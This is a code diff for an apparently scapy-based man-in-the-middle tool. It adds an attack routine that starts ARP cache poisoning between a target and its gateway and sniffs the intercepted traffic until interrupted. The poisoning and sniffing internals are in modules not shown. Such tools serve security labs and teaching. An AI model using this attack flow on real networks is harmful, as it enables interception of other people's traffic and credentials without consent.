@@ -1,8 +1,11 @@
 from . import arpspoof
 from . import packetsniff
 from . import utils
+from scapy.interfaces import NetworkInterface
+from scapy.config import conf
 
 
+# TODO: move ip forwarding into here??
 class MITM:
     def __init__(
         self,
@@ -15,5 +18,25 @@ class MITM:
         self.gateway = gateway
 
     def attack(self):
-        pass
         gateway = self.gateway or utils.get_gateway_address(self.iface)
+        spoofer = arpspoof.Spoofer(self.target, gateway, self.iface)
+        sniffer = packetsniff.Sniffer(self.iface)
+        print(
+            f"starting attack... iface={self.iface.name}, target={self.target}, gateway={self.gateway}"
+        )
+
+        print("-> poisoning ARP caches ...")
+        spoofer.start()
+
+        print("-> sniffing: press Ctrl-C to stop")
+        sniffer.start()
+
+        # TODO: extract for more flexibility?
+        try:
+            sniffer.join()
+        except KeyboardInterrupt:
+            # NOTE: sniffer automatically stops since it was joined with main thread
+            print("\n-> cleaning up...")
+        finally:
+            spoofer.stop()
+            # TODO: summary?
